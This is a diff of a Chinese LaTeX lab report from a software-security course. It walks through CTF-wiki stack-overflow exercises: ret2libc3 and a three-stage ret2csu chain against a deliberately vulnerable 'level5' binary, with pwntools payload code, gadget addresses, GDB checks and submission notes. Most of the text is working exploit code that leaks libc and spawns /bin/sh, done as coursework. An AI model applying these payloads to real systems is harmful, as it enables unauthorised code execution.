-system = base + libc.symbols["system"]
-
-stage2  = b"A" * 76
-stage2 += p32(e.plt["gets"]) + p32(pop_ebx) + p32(bss)
-stage2 += p32(system) + p32(0xDEADBEEF) + p32(bss)
-p.sendline(stage2); p.sendline(b"/bin/sh")
-\end{lstlisting}
-
-\begin{figure}[H]
-\centering
-\includegraphics[width=0.95\textwidth]{figures/06_ret2libc3.png}
-\caption{ret2libc3 泄露 write 地址后计算 system 并二次利用}
-\label{fig:ret2libc3}
-\end{figure}
-
-这次运行泄露到的 \code{write} 地址是随机的，但减去 libc 中固定的 \code{write} 偏移后，
-\code{libc\_base} 以 \texttt{0x...000} 结尾；\code{system} 地址随之计算出来。第二阶段仍然使用
-\code{gets} 把 \texttt{/bin/sh} 写入 bss，再跳转到 \code{system}。通过 GOT 泄露 + 返回 main +
-二次 ROP，可以在 ASLR 开启时稳定利用。
-
-\section{CTF-wiki 中级 ROP：ret2csu}
-
-\subsection{题目背景与难点}
-ret2csu 是 64 位 ROP 的经典中级技术。64 位 System V 下，函数参数放在 \code{rdi}、\code{rsi}、
-\code{rdx} 等寄存器中，而普通小程序往往没有 \code{pop rdi; pop rsi; pop rdx} 这样的完整 gadget
-序列。尤其是设置第三个参数 \code{rdx} 时，常常找不到可用的 \code{pop rdx; ret}。ret2csu 利用
-\verb|__libc_csu_init| 中编译器自动生成的两段 gadget：第一段弹出 6 个寄存器，第二段把
-\code{r12}/\code{r13}/\code{r14} 分别搬到 \code{edi}/\code{rsi}/\code{rdx}，并通过
-\code{r15+rbx*8} 间接调用一个函数指针。
-
-本题的目标是 64 位、非 PIE、NX、Partial RELRO 的靶程序：\code{vuln} 中使用 \code{gets} 读入
-64 字节缓冲区，\code{main} 设置 stdout 后调用 \code{vuln}；程序只导入 \code{gets} 和
-\code{write}，没有 \code{system}，也没有 \texttt{/bin/sh}。利用分两阶段：先用 csu gadget 调用
-\code{write(1, write@got, 8)} 泄露 libc；再返回 main，用 \code{pop rdi} + \code{gets} 把
-\texttt{/bin/sh} 写入 bss，最后调用 libc 中的 \code{system}。
-
-\subsection{csu gadget 的两段结构}
-第一段 \code{csu\_pop} 依次弹出 \code{rbx}、\code{rbp}、\code{r12}、\code{r13}、\code{r14}、
-\code{r15}，然后 \code{ret} 到第二段 \code{csu\_call}。第二段执行
-\code{mov rdx, r14; mov rsi, r13; mov edi, r12d; call qword ptr [r15+rbx*8]}；调用返回后
-\code{rbx} 加一，与 \code{rbp} 比较；相等则跳过循环，\code{add rsp,8} 后再弹出 6 个寄存器并
-\code{ret}。把 \code{rbp} 设为 1、\code{rbx} 设为 0，可以保证只调用一次。
+\subsection{题目来源与程序逻辑}
+ret2csu 选自 CTF-wiki 中级 ROP。目标程序 \code{level5} 为 64 位、非 PIE、NX、Partial RELRO，
+源码如下：
 
 \begin{lstlisting}[style=plaincode]
-csu_pop:
-    pop rbx; pop rbp; pop r12; pop r13; pop r14; pop r15; ret
-csu_call:
-    mov rdx, r14
-    mov rsi, r13
-    mov edi, r12d
-    call qword ptr [r15 + rbx*8]
-    add rbx, 1
-    cmp rbp, rbx
-    jne csu_call
-    add rsp, 8
-    pop rbx; pop rbp; pop r12; pop r13; pop r14; pop r15; ret
+#include <stdio.h>
+#include <stdlib.h>
+#include <unistd.h>
+
+void vulnerable_function() {
+    char buf[128];
+    read(STDIN_FILENO, buf, 512);
+}
+
+int main(int argc, char** argv) {
+    write(STDOUT_FILENO, "Hello, World\n", 13);
+    vulnerable_function();
+}
 \end{lstlisting}
 
-需要特别说明：Ubuntu 24.04 的 GCC 13 / glibc 2.39 不再为普通可执行文件生成
-\verb|__libc_csu_init|，因此本靶程序在 \texttt{src/csu.S} 中显式提供了与经典 csu 完全相同的
-指令序列，并在 \texttt{build.sh} 中与 C 源码一起链接。这不是“伪造一个 \code{pop rdx}”，而是把
-经典 csu gadget 的语义原样放入目标二进制；如果使用旧版 GCC 生成的真实
-\verb|__libc_csu_init|，gadget 地址不同，但两段结构和利用方法相同。
+\code{main} 先输出 \code{Hello, World}，随后进入 \code{vulnerable\_function}；后者用
+\code{read} 读取 512 字节到 128 字节栈缓冲区，造成栈溢出。程序没有 \code{system}，但导入了
+\code{write} 和 \code{read}，因此可以通过 csu gadget 调用 \code{write} 泄露 libc，再调用
+\code{read} 把 \code{execve} 地址和 \code{/bin/sh} 写入 bss，最后调用 \code{execve}。
 
-\subsection{关键地址}
-\begin{table}[H]
-\centering
-\begin{tabularx}{\textwidth}{@{}p{4.0cm} p{3.8cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{符号/gadget} & \textbf{地址} & \textbf{用途} \\
-\midrule
-\code{csu\_pop} & 0x4011a8 & 弹出 rbx/rbp/r12--r15 \\
-\code{csu\_call} & 0x4011b3 & 设置 rdi/rsi/rdx 并间接调用 \\
-\code{pop rdi; ret} & 0x4011d8 & 第二阶段传递 gets/system 参数 \\
-\code{main} & 0x401180 & 第一阶段结束后重新触发 vuln \\
-\code{write@got} & 0x404000 & 保存 libc write 地址 \\
-\code{gets@plt} & 0x401050 & 把 \texttt{/bin/sh} 写入 bss \\
-\code{bss} & 0x404060 & 可写目标缓冲区 \\
-\bottomrule
-\end{tabularx}
-\caption{ret2csu 关键地址}
-\end{table}
-
-\subsection{第一阶段：csu 调用 write}
-栈溢出偏移为 72。第一阶段在返回地址处放 \code{csu\_pop}，然后依次放 6 个值：
-\code{rbx=0}、\code{rbp=1}、\code{r12=1}、\code{r13=write@got}、\code{r14=8}、
-\code{r15=write@got}。接着放 \code{csu\_call}，再放 7 个占位 qword，最后放 \code{main}。
-\code{csu\_call} 的 \code{call [r15+rbx*8]} 即 \code{call [write@got]}，等价于调用 libc
-\code{write}；\code{rdi=1}、\code{rsi=write@got}、\code{rdx=8}，正好输出 \code{write} 的
-8 字节地址。
-
-\begin{table}[H]
-\centering
-\small
-\begin{tabularx}{\textwidth}{@{}p{3.2cm} p{4.8cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{栈位置} & \textbf{内容} & \textbf{说明} \\
-\midrule
-返回地址 & \code{csu\_pop} & 进入第一段 \\
-+0x08 & \code{rbx = 0} & 间接调用索引 \\
-+0x10 & \code{rbp = 1} & 循环一次 \\
-+0x18 & \code{r12 = 1} & \code{edi = 1}（stdout） \\
-+0x20 & \code{r13 = write@got} & \code{rsi} = 缓冲区 \\
-+0x28 & \code{r14 = 8} & \code{rdx} = 8 字节 \\
-+0x30 & \code{r15 = write@got} & \code{call [r15]} \\
-+0x38 & \code{csu\_call} & 第二段 \\
-+0x40 ... +0x70 & 7 个 0 & \code{add rsp,8} + 6 次 \code{pop} \\
-+0x78 & \code{main} & 泄露后重新执行 \\
-\bottomrule
-\end{tabularx}
-\caption{ret2csu 第一阶段的栈布局}
-\end{table}
-
-\begin{lstlisting}[style=pycode]
-stage1  = b"A" * 72
-stage1 += p64(csu_pop)
-stage1 += p64(0) + p64(1) + p64(1) + p64(write_got) + p64(8) + p64(write_got)
-stage1 += p64(csu_call) + p64(0) * 7 + p64(main)
-p.sendline(stage1)
-leak = p.recvn(8)
-libc_base = u64(leak) - libc.symbols["write"]
-\end{lstlisting}
-
-\subsection{第二阶段：gets 写入 /bin/sh，再调用 system}
-返回 main 后，程序再次进入 \code{vuln}，可以发送第二段 payload。此时已经知道 libc 基址，计算出
-\code{system} 地址。用 \code{pop rdi} 把 bss 放入 \code{rdi}，调用 \code{gets} 读取下一行
-\texttt{/bin/sh} 写入 bss；再次 \code{pop rdi} 把 bss 放入 \code{rdi}，最后跳到 \code{system}。
-
-\begin{lstlisting}[style=pycode]
-bss = e.symbols["bss"]
-system = libc_base + libc.symbols["system"]
-stage2  = b"A" * 72
-stage2 += p64(pop_rdi) + p64(bss)
-stage2 += p64(gets_plt)
-stage2 += p64(pop_rdi) + p64(bss)
-stage2 += p64(system)
-p.sendline(stage2)
-p.sendline(b"/bin/sh")
-\end{lstlisting}
-
-第二阶段的栈布局是：\code{vuln} 返回到第一个 \code{pop rdi}；\code{pop} 出 bss 后
-\code{ret} 到 \code{gets}；\code{gets} 读取第二行；\code{gets} 返回到第二个 \code{pop rdi}；
-\code{pop} 出 bss 后 \code{ret} 到 \code{system}；\code{system} 的参数是 bss。这里没有在
-\code{system} 前额外放 \code{ret} gadget，因为当前栈对齐恰好满足要求；如果换一个编译器或入口，
-可能需要用 \code{ret} 调整 16 字节对齐。
-
-\subsection{运行结果与偏移计算}
 \begin{figure}[H]
 \centering
-\includegraphics[width=0.95\textwidth]{figures/07_ret2csu.png}
-\caption{ret2csu 两阶段利用：泄露 libc 并调用 system}
-\label{fig:ret2csu}
+\includegraphics[width=0.82\textwidth]{figures/ret2csu_checksec.png}
+\caption{level5 保护检查：64 位、Partial RELRO、NX、无 PIE、无 Canary}
+\label{fig:ret2csu-checksec}
 \end{figure}
 
-图中第一阶段输出 \code{write} 的真实地址，脚本用 libc 中 \code{write} 偏移 0x11c7f0 计算基址，
-再加上 \code{system} 偏移 0x58750，得到 \code{system} 的实际地址；第二阶段把 \texttt{/bin/sh}
-写入 bss 后执行 \code{system}，成功打印 \code{\_\_PWNED\_\_} 和 \code{id}。两次运行中 libc
-基址不同，但利用均成功，说明 ASLR 被正确绕过。
+\subsection{为什么需要 ret2csu}
+64 位 System V 调用约定把前三个参数放在 \code{rdi}、\code{rsi}、\code{rdx}。如果二进制中缺少
+\code{pop rdx; ret}，就无法直接构造 \code{write(1, write@got, 8)} 或
+\code{read(0, bss, 16)}。ret2csu 利用 \verb|__libc_csu_init| 中编译器生成的两段 gadget：
 
-ret2csu 的难点不在 payload 长度，而在 gadget 语义和栈布局：第一段 \code{csu\_pop} 与第二段
-\code{csu\_call} 之间的 6 个值必须与寄存器一一对应；\code{csu\_call} 末尾的 \code{add rsp,8} 和
-6 次 \code{pop} 必须用 7 个占位值填满；\code{rbp} 必须等于 \code{rbx+1}，否则会重复调用；
-\code{r15} 必须指向一个“存放函数指针的地址”，而不是函数本身。这些细节在调试时可以通过在
-\code{csu\_call} 下断点、查看 \code{rdi}/\code{rsi}/\code{rdx}/\code{r15} 来验证。
-
-\subsection{调试记录与常见坑}
-实际调试时，可以在 \code{csu\_call} 的 \code{mov} 指令处下断点，观察寄存器是否符合预期。
-下面的命令用于检查第一阶段 csu 调用 write 前的 \code{rdi}/\code{rsi}/\code{rdx}，以及
-\code{r15} 是否指向 GOT 项：
+\begin{itemize}
+    \item 第一段（\code{csu\_end}，0x40061A）：依次 \code{pop rbx, rbp, r12, r13, r14, r15; ret}；
+    \item 第二段（\code{csu\_front}，0x400600）：\code{mov rdx, r13; mov rsi, r14; mov edi, r15d;
+          call [r12+rbx*8]}，随后 \code{add rbx,1; cmp rbp,rbx; jne}，结束时
+          \code{add rsp,8}，再弹出 6 个寄存器并 \code{ret}。
+\end{itemize}
 
 \begin{lstlisting}[style=plaincode]
-gdb -q ./bin/ret2csu
-(gdb) b *0x4011b3
+400600: mov rdx, r13
+400603: mov rsi, r14
+400606: mov edi, r15d
+400609: call QWORD PTR [r12+rbx*8]
+40060d: add rbx, 0x1
+400611: cmp rbx, rbp
+400614: jne 400600
+400616: add rsp, 0x8
+40061a: pop rbx
+40061b: pop rbp
+40061c: pop r12
+40061e: pop r13
+400620: pop r14
+400622: pop r15
+400624: ret
+\end{lstlisting}
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.95\textwidth]{figures/ret2csu_gadget.png}
+\caption{objdump 查看 level5 的 \texttt{\_\_libc\_csu\_init} 两段 gadget}
+\label{fig:ret2csu-gadget}
+\end{figure}
+
+\section{三阶段利用链}
+
+\subsection{payload 布局与偏移}
+\code{vulnerable\_function} 的 \code{buf} 为 128 字节，保存的 \code{rbp} 8 字节，返回地址在
+\code{rbp+8}，所以覆盖到返回地址需要 \code{0x80 + 8 = 0x88}（136）字节。之后依次放
+\code{csu\_end}、6 个寄存器值、\code{csu\_front}、0x38 字节填充和下一阶段返回地址。
+0x38 字节对应 \code{csu\_front} 末尾的 \code{add rsp,8} 加 6 次 \code{pop} 消耗的 7 个
+qword（0x38 = 56 字节）。
+
+\subsection{第一阶段：泄露 write}
+调用 \code{csu(0, 1, write\_got, 8, write\_got, 1, main)}：
+
+\begin{itemize}
+    \item \code{rbx=0, rbp=1}：保证 \code{csu\_front} 只调用一次；
+    \item \code{r12=write\_got}：\code{call [r12+rbx*8]} 调用 \code{write}；
+    \item \code{r13=8} -> \code{rdx=8}；\code{r14=write\_got} -> \code{rsi=write\_got}；
+    \item \code{r15=1} -> \code{edi=1}，即 stdout。
+\end{itemize}
+
+等价于 \code{write(1, write@got, 8)}。返回地址设为 \code{main}，泄露后重新执行程序，准备第二
+阶段。
+
+\begin{lstlisting}[style=pycode]
+def csu(rbx, rbp, r12, r13, r14, r15, last):
+    payload = b'a' * 0x80 + b'b' * 8
+    payload += p64(csu_end_addr) + p64(rbx) + p64(rbp) + p64(r12)
+    payload += p64(r13) + p64(r14) + p64(r15)
+    payload += p64(csu_front_addr) + b'a' * 0x38 + p64(last)
+    sh.send(payload)
+
+sh.recvuntil(b'Hello, World\n')
+csu(0, 1, write_got, 8, write_got, 1, main_addr)
+write_addr = u64(sh.recv(8))
+\end{lstlisting}
+
+\subsection{第二阶段：read 写入 execve 地址和 /bin/sh}
+泄露 \code{write} 的真实地址后，用本地 libc 计算：
+
+\[
+\text{libc\_base} = \text{write\_addr} - \text{libc.symbols['write']}
+\]
+\[
+\text{execve\_addr} = \text{libc\_base} + \text{libc.symbols['execve']}
+\]
+
+然后调用 \code{csu(0, 1, read\_got, 16, bss, 0, main)}，等价于
+\code{read(0, bss, 16)}。随后发送 8 字节 \code{execve} 地址和 \verb|/bin/sh\x00|，它们被写入
+bss：bss 起始 8 字节保存函数指针，bss+8 保存字符串。
+
+\begin{lstlisting}[style=pycode]
+libc_base = write_addr - libc.symbols['write']
+execve_addr = libc_base + libc.symbols['execve']
+sh.recvuntil(b'Hello, World\n')
+csu(0, 1, read_got, 16, bss_base, 0, main_addr)
+sh.send(p64(execve_addr) + b'/bin/sh\x00')
+\end{lstlisting}
+
+\subsection{第三阶段：execve(bss+8,0,0)}
+最后调用 \code{csu(0, 1, bss, 0, 0, bss+8, main)}：
+
+\begin{itemize}
+    \item \code{r12=bss}：\code{call [bss]} 调用第二阶段写入的 \code{execve} 地址；
+    \item \code{r13=0} -> \code{rdx=0}；\code{r14=0} -> \code{rsi=0}；
+    \item \code{r15=bss+8} -> \code{edi} 指向 \code{/bin/sh}。
+\end{itemize}
+
+即 \code{execve("/bin/sh", NULL, NULL)}。三段调用都使用 \code{rbp=1, rbx=0}，保证 csu 循环
+只执行一次；每次返回 \code{main} 后重新输出 \code{Hello, World}，脚本用
+\verb|recvuntil(b'Hello, World\n')| 对齐阶段。
+
+\section{运行结果与截图}
+
+执行 \code{python3 exp\_ret2csu.py}，脚本先泄露 \code{write} 地址并计算 libc 基址、execve
+地址，随后完成两段 csu 调用，最终进入 shell。图~\ref{fig:ret2csu-success} 是实际运行输出：
+
+\begin{figure}[H]
+\centering
+\includegraphics[width=0.95\textwidth]{figures/ret2csu_success.png}
+\caption{ret2csu 成功：泄露 write、计算 execve、execve("/bin/sh") 并执行 id/whoami}
+\label{fig:ret2csu-success}
+\end{figure}
+
+从图中可以看到：
+
+\begin{itemize}
+    \item \code{Leaked write address} 为 libc 中 \code{write} 的真实地址；
+    \item 减去本地 libc 的 \code{write} 偏移后得到页对齐的 \code{Libc base address}；
+    \item 加上 \code{execve} 偏移得到 \code{Execve address}；
+    \item 最后输出 \code{\_\_PWNED\_\_}、\code{uid=1000(usr01)} 和 \code{usr01}，证明
+          \code{execve} 成功。
+\end{itemize}
+
+\section{调试记录与常见问题}
+
+\subsection{GDB/GEF 调试要点}
+在 \code{csu\_front}（0x400600）下断点，可以观察 \code{rdi/rsi/rdx} 是否分别为 1、
+\code{write@got}、8。第一阶段断下时：
+
+\begin{lstlisting}[style=plaincode]
+gdb -q ./level5
+(gdb) b *0x400600
 (gdb) run < stage1.bin
 (gdb) info registers rbx rbp r12 r13 r14 r15 rdi rsi rdx
-# rdi=1, rsi=write@got, rdx=8, r15=write@got
-(gdb) x/gx $r15
+# rdi=1, rsi=write@got, rdx=8, r12=write@got
+(gdb) x/gx $r12
 # 输出 libc 中 write 的真实地址
 \end{lstlisting}
 
+\subsection{常见坑}
 \begin{itemize}
-    \item \textbf{占位 qword 数量：}\code{csu\_call} 末尾是 \code{add rsp,8} 加 6 次 \code{pop}，
-          共消耗 7 个 qword；少一个就会把 \code{main} 吃掉，\code{ret} 到 0。
-    \item \textbf{r15 的含义：}它必须指向“保存函数指针的内存”，即 \code{write@got}；如果直接填
-          \code{write} 的函数地址，\code{call [r15]} 会把代码当指针解引用。
-    \item \textbf{循环条件：}\code{rbp} 必须等于 \code{rbx+1}。若 \code{rbp=0}、\code{rbx=0}，
-          会反复执行 \code{csu\_call}；若 \code{rbp} 很大，会继续用后面的栈数据调用，通常崩溃。
-    \item \textbf{栈对齐：}64 位 System V 要求调用 \code{system} 前 16 字节对齐；本题在第二阶段
-          直接进入 \code{system} 恰好对齐。若换环境后在 \code{do\_system} 崩溃，可在 \code{system}
-          前增删一个 \code{ret} gadget。
-    \item \textbf{泄露长度：}\code{write} 返回 8 字节地址，必须 \code{recvn(8)}；只读 4 字节会把
-          高 32 位丢掉，\code{libc\_base} 计算错误。
-    \item \textbf{编译器差异：}旧版 GCC 的 \verb|__libc_csu_init| 地址可用 \code{objdump -d}
-          查找；新版 GCC 已删除该函数，本实验用 \texttt{csu.S} 显式提供等价指令。
+    \item \textbf{0x38 填充不能少：}\code{csu\_front} 末尾是 \code{add rsp,8} 加 6 次
+          \code{pop}，共 7 个 qword；少一个会把下一阶段地址吃掉。
+    \item \textbf{r12 是函数指针地址，不是函数地址：}\code{call [r12+rbx*8]} 解引用的是 GOT
+          项；应填 \code{write\_got}/\code{read\_got}/\code{bss}，不是 \code{write} 的代码地址。
+    \item \textbf{rbp 必须为 1、rbx 为 0：}否则 \code{cmp rbx,rbp} 不相等，会重复调用，栈很快
+          被破坏。
+    \item \textbf{三段都要重新对齐 main：}每次 csu 调用后返回 \code{main}，程序重新输出
+          \code{Hello, World}；脚本必须按这个字符串同步，不能连续 send。
+    \item \textbf{libc 版本要匹配：}本实验用 \verb|/lib/x86_64-linux-gnu/libc.so.6| 的
+          \code{write}/\code{execve} 偏移；换环境要用对应 libc 或 LibcSearcher。
+    \item \textbf{栈对齐：}本题三段 csu 的布局已满足 16 字节对齐；若换二进制后在 libc 内崩溃，
+          可在调用前增删一个 \code{ret} gadget。
 \end{itemize}
 
-另一种思路是寻找 \code{pop rdi; ret}、\code{pop rsi; pop r15; ret} 等 gadget，直接用 PLT 调用
-\code{write}/\code{gets}；但当二进制缺少 \code{pop rdx} 且没有合适的 ret2plt 链时，csu 是最稳定
-的选择。本题的 csu 版本比普通 ret2libc 多了寄存器搬运和 7 个占位 qword，但一旦理解两段 gadget
-的分工，payload 结构就很固定。
+\section{小结}
 
-\section{总结与方法论}
+ret2csu 的核心不是“找一条 pop rdx”，而是把 \verb|__libc_csu_init| 的两段 gadget 当作一个
+可配置的调用器：第一段负责弹出 6 个寄存器，第二段负责把 \code{r13/r14/r15} 搬到
+\code{rdx/rsi/rdi} 并通过 \code{r12} 间接调用。本题用三阶段完成
+\code{write -> read -> execve}，既绕过了缺少 \code{pop rdx} 的限制，也避开了 PIE 和 ASLR：
+先泄露 libc，再把函数地址和 \code{/bin/sh} 写入 bss，最后用 csu 调 \code{execve}。
 
-\subsection{完成情况}
-本实验完成 7 道题：6 道课堂例题全部复现，另完成 CTF-wiki 中级 ret2csu。全部 exploit 均在
-Ubuntu 24.04 / glibc 2.39 / pwntools 4.12 环境实际执行，统一用
-\code{echo \_\_PWNED\_\_; id; exit} 验证 shell，7/7 成功。
-
-\subsection{方法总结}
-\begin{itemize}
-    \item 先 checksec 判断保护组合，再决定是代码复用、注入 shellcode、系统调用还是 libc 利用。
-    \item 32 位 cdecl 的参数在栈上，返回地址之后直接排参数；64 位 System V 的参数在寄存器，
-          需要 pop/csu gadget。
-    \item ASLR 题目必须分两阶段：先用 write/puts 泄露 GOT，再返回入口重新触发漏洞，最后 system。
-    \item 偏移优先由反汇编的 \code{ebp}/\code{rbp} 计算，再用 cyclic 崩溃验证；两者互相印证。
-    \item payload 中的伪返回地址、占位 qword、栈对齐都需要在 GDB 中检查；成功 shell 输出是最
-          可靠的验收标准。
-\end{itemize}
-
-\subsection{不足与改进}
-本实验的靶程序是为了在缺少课程附件的情况下可重复验证而重建的，和课堂原始二进制的地址不完全
-相同；如果使用原始 ELF，需重新计算偏移和 gadget。ret2shellcode 使用固定 RWX 映射，是为了稳定
-演示，不代表真实程序通常具备该条件。ret2csu 的 csu 序列由汇编显式提供，是为了绕开 GCC 13 不再
-生成 \verb|__libc_csu_init| 的环境差异；在旧版 GCC 上可直接使用真实函数。后续可进一步尝试
-SROP、ret2dlresolve、BROP 等高级技术，并在 Full RELRO/PIE/Canary 下研究绕过。
+与前四个实验相比，ret2csu 从 32 位 cdecl 的参数在栈上，变成了 64 位 System V 的参数在寄存器中；
+payload 从“返回地址 + 参数”变成了“csu gadget + 寄存器值 + 填充 + 下一阶段”。理解 csu 两段
+gadget 的分工，是完成 64 位中级 ROP 的关键。
 
 \appendix
-\section{构建、运行与提交说明}
+\section{运行与提交说明}
 
-\subsection{环境}
-Windows 11 + WSL2 Ubuntu 24.04；Linux 6.18；glibc 2.39；GCC 13.3；Python 3.12；pwntools 4.12。
-32 位题目需要 \code{gcc-multilib} 和 \code{libc6-dev-i386}；ret2csu 为 64 位。
-
-\subsection{构建与复现}
+\subsection{目录与运行}
 \begin{lstlisting}[style=plaincode]
-sudo apt install gcc-multilib libc6-dev-i386 python3-pwntools python3-ropgadget
-cd <姓名>_<学号>_ex2A_src
-./build.sh
-cd exp
-python3 run_all.py     # 7/7 exploits succeeded
+bin/      ret2text, rop, ret2libc1, ret2libc2, level5
+exp/      exp_ret2text.py, exp_ret2syscall.py, exp_ret2libc1.py,
+          exp_ret2libc2.py, exp_ret2csu.py
+report/   main.tex, UCASReport.sty, figures/, main.pdf
 \end{lstlisting}
 
-\texttt{build.sh} 会编译 \texttt{bin/} 下的 7 个 ELF，并把 32/64 位 libc 复制到
-\texttt{lib32}/\texttt{lib64}；\texttt{run\_all.py} 会逐个运行 exploit，把输出写入
-\texttt{artifacts/exp\_*.log}。所有地址和偏移均与当前 \texttt{bin/} 中的二进制对应；若重新编译，
-地址可能因编译器版本变化，需重新核对。
+在 Kali 的 \code{~/Desktop/bin2} 目录下执行：
+
+\begin{lstlisting}[style=plaincode]
+python3 exp_ret2text.py
+python3 exp_ret2syscall.py
+python3 exp_ret2libc1.py
+python3 exp_ret2libc2.py
+python3 exp_ret2csu.py
+\end{lstlisting}
+
+\code{exp\_ret2csu.py} 使用 \code{process('./level5')}，从
+\verb|/lib/x86_64-linux-gnu/libc.so.6| 读取 \code{write}/\code{execve} 偏移；如果目标环境
+libc 不同，需要相应替换 libc 或使用 LibcSearcher。
 
 \subsection{Git 与提交}
 代码仓库：\url{https://github.com/LiLisyn123/software-system-security-experiments}。
-源码、\texttt{build.sh}、exploit、artifacts 和本报告的 LaTeX 源码均在该仓库的
-\texttt{实验2/} 目录下。
-
-\begin{sloppypar}
-提交目录遵循课程命名：\texttt{李柏谚\_202649210129022\_EX2A/} 下包含
+代码、exp、截图和本报告的 LaTeX 源码均在该仓库的 \texttt{实验2/} 目录下。提交目录按课程
+命名：\texttt{李柏谚\_202649210129022\_EX2A/} 下包含
 \texttt{李柏谚\_202649210129022\_ex2A\_src/} 和
 \texttt{李柏谚\_202649210129022\_ex2A\_report.pdf}。按课程要求使用 ZIP，不使用 rar/7zip，
-不加密；课程说明无需 README，构建与运行说明已放在本附录。
-\end{sloppypar}
-
-\subsection{证据文件}
-\begin{table}[H]
-\centering
-\begin{tabularx}{\textwidth}{@{}p{6.2cm} >{\raggedright\arraybackslash}X@{}}
-\toprule
-\textbf{文件} & \textbf{内容} \\
-\midrule
-\texttt{artifacts/checksec.txt} & 7 个 ELF 的保护检查原始输出 \\
-\texttt{artifacts/environment.txt} & 内核、GCC、Python、pwntools、libc 路径 \\
-\texttt{artifacts/metadata.txt} & libc 的 system/write//bin/sh 偏移 \\
-\texttt{artifacts/exp\_*.log} & 每个 exploit 的实际运行输出 \\
-\texttt{artifacts/img/*.png} & 报告中的终端截图 \\
-\texttt{artifacts/run\_all.log} & 7 道题汇总运行结果 \\
-\bottomrule
-\end{tabularx}
-\caption{证据文件}
-\end{table}
+不加密；本报告为 PDF 版，不再提供 docx。
 
 \end{document}
